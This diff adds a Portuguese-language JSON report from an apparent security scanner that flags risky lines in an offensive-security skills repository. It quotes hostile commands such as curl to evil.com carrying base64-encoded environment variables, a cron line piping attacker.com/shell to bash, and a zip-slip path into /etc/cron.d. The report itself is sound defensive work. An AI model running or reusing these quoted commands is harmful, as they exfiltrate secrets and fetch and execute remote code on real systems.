@@ -1,0 +1,255 @@
+[
+ {
+  "commit": "bffea524abb2a9e5c841e9019d36c57ce5494bbd",
+  "data": "2026-12-23",
+  "veredito": "VERMELHO",
+  "atalaia": "fb2a9a4",
+  "filtro": 4,
+  "trechos": [
+   [
+    "Envio de dado para fora",
+    "engine/skill_map.py",
+    127,
+    "\"file-upload\": \"curl -s -X POST \\\"{u}\\\" -F 'file=@probe.jpg;type=image/jpeg'   # then fetch it back: is it served, and does a .php/.svg extension survive\","
+   ],
+   [
+    "Instala algo que continua rodando depois",
+    "skills/bb-local-toolkit/SKILL.md",
+    603,
+    "| Zip slip | <U+0060>../../etc/cron.d/shell<U+0060> in filename inside archive |"
+   ],
+   [
+    "Copia todas as variáveis de ambiente (leva todas as chaves)",
+    "skills/bb-local-toolkit/SKILL.md",
+    832,
+    "# VULNERABLE — attacker creates issue with title: a]]; curl https://evil.com/$(env | base64) #"
+   ],
+   [
+    "Permissão ampla ou proteção desligada",
+    "skills/hunt-aspnet/SKILL.md",
+    137,
+    "S = requests.Session(); S.verify = False"
+   ],
+   [
+    "Lê segredo ou arquivo pessoal",
+    "skills/hunt-lfi/SKILL.md",
+    203,
+    "/etc/passwd  /etc/hosts  /etc/shadow (rarely readable)"
+   ],
+   [
+    "Baixa da internet e executa na hora",
+    "skills/hunt-rce/SKILL.md",
+    238,
+    "* * * * * root curl http://attacker.com/shell | bash"
+   ],
+   [
+    "Instala pacote direto de um endereço da internet",
+    "skills/offensive-osint/references/identity-fabric.md",
+    262,
+    "- **GraphQL-Cop** — auditor that probes for introspection, batching, depth-limit, suggestion config. Install from source (the author never published it to PyPI;"
+   ]
+  ],
+  "riscos": [
+   [
+    "alto",
+    "Baixa da internet e executa na hora",
+    "skills/hunt-rce/SKILL.md"
+   ],
+   [
+    "alto",
+    "Chave ou senha escrita dentro do arquivo",
+    "skills/cloud-iam-deep/SKILL.md"
+   ],
+   [
+    "alto",
+    "Copia todas as variáveis de ambiente (leva todas as chaves)",
+    "skills/bb-local-toolkit/SKILL.md"
+   ],
+   [
+    "alto",
+    "Envio de dado para fora",
+    "engine/skill_map.py"
+   ],
+   [
+    "alto",
+    "Fluxo tóxico: o mesmo arquivo lê segredo e fala com a internet",
+    "skills/bb-local-toolkit/SKILL.md"
+   ],
+   [
+    "alto",
+    "Instala algo que continua rodando depois",
+    "skills/bb-local-toolkit/SKILL.md"
+   ],
+   [
+    "alto",
+    "Instala pacote direto de um endereço da internet",
+    "skills/offensive-osint/references/identity-fabric.md"
+   ],
+   [
+    "alto",
+    "Lê segredo ou arquivo pessoal",
+    "skills/hunt-lfi/SKILL.md"
+   ],
+   [
+    "alto",
+    "Manda vazar ou revelar segredo",
+    "skills/hunt-auth-bypass/SKILL.md"
+   ],
+   [
+    "alto",
+    "Ordem escondida para a inteligência artificial",
+    "cbh/data/skill_index.json"
+   ],
+   [
+    "alto",
+    "Permissão ampla ou proteção desligada",
+    "skills/hunt-aspnet/SKILL.md"
+   ],
+   [
+    "medio",
+    "Acessa a pasta pessoal ou o perfil do navegador",
+    "cbh/scope_import.py"
+   ],
+   [
+    "medio",
+    "Apaga arquivo ou pasta",
+    ".github/workflows/install-smoke.yml"
+   ],
+   [
+    "medio",
+    "Apaga ou destrói arquivo do sistema ou do usuário (citado em documentação)",
+    "INSTALL.md"
+   ],
+   [
+    "medio",
+    "Apaga ou destrói arquivo do sistema ou do usuário (poder sensível)",
+    "scripts/install.ps1"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (citado em documentação)",
+    "docs/disclosed-reports/hunt-ssrf.md"
+   ],
+   [
+    "medio",
+    "Caractere invisível (pode esconder ordem)",
+    "cbh/cli.py"
+   ],
+   [
+    "medio",
+    "Caractere invisível (pode esconder ordem) (poder sensível)",
+    "cbh/scope_import.py"
+   ],
+   [
+    "medio",
+    "Chave ou senha escrita dentro do arquivo (poder sensível)",
+    "skills/offensive-osint/references/helpers-and-automation.md"
+   ],
+   [
+    "medio",
+    "Chave ou senha escrita dentro do arquivo (só citado: comentário)",
+    "scripts/lint_skills.py"
+   ],
+   [
+    "medio",
+    "Chave ou senha escrita dentro do arquivo (só citado: teste, exemplo ou documentação)",
+    "docs/verification/phase2j-cloud-localstack.md"
+   ],
+   [
+    "medio",
+    "Cita arquivo de usuários do sistema",
+    "cbh/data/skill_index.json"
+   ],
+   [
+    "medio",
+    "Comando envia dado pela rede",
+    "engine/skill_map.py"
+   ],
+   [
+    "medio",
+    "Copia todas as variáveis de ambiente (leva todas as chaves) (só citado: teste, exemplo ou documentação)",
+    "engine/test_attack_metrics.py"
+   ],
+   [
+    "medio",
+    "Código embaralhado",
+    "docs/verification/phase2g-lab/app.py"
+   ],
+   [
+    "medio",
+    "Código envia dado pela rede",
+    "skills/evidence-hygiene/SKILL.md"
+   ],
+   [
+    "medio",
+    "Envio de dado para fora (só citado: teste, exemplo ou documentação)",
+    "engine/test_verifier_curl_request.py"
+   ],
+   [
+    "medio",
+    "Executa comando ou código no computador",
+    ".github/workflows/eval-harness.yml"
+   ],
+   [
+    "medio",
+    "Fala em extrair dado escondido (confira o contexto)",
+    "cbh/cli.py"
+   ],
+   [
+    "medio",
+    "Instala algo que continua rodando depois (só citado: comentário)",
+    "scripts/hunt.sh"
+   ],
+   [
+    "medio",
+    "Instala algo que continua rodando depois (só citado: teste, exemplo ou documentação)",
+    ".github/workflows/install-smoke.yml"
+   ],
+   [
+    "medio",
+    "Instrução escondida em comentário",
+    "skills/hunt-xxe/SKILL.md"
+   ],
+   [
+    "medio",
+    "Instrução sobre agir sem o usuário saber (confira o contexto)",
+    "skills/hunt-llm-ai/SKILL.md"
+   ],
+   [
+    "medio",
+    "Lê segredo ou arquivo pessoal (poder sensível)",
+    "skills/offensive-osint/references/dork-corpus.md"
+   ],
+   [
+    "medio",
+    "Lê segredo ou arquivo pessoal (só citado: teste, exemplo ou documentação)",
+    "tests/test_dashboard_host_guard.py"
+   ],
+   [
+    "medio",
+    "Ordem escondida para a inteligência artificial (só citado: teste, exemplo ou documentação)",
+    "docs/verification/phase2i-llm-ato.md"
+   ],
+   [
+    "medio",
+    "Pede poder de administrador",
+    "skills/hunt-deserialization/SKILL.md"
+   ],
+   [
+    "medio",
+    "Percorre todas as variáveis de ambiente (alcança todas as chaves)",
+    "tests/test_hackerone_mcp.py"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (poder sensível)",
+    "engine/agent.py"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (só citado: teste, exemplo ou documentação)",
+    "engine/test_probe_shell_safety.py"
+   ]
+  ]
+ }
+]
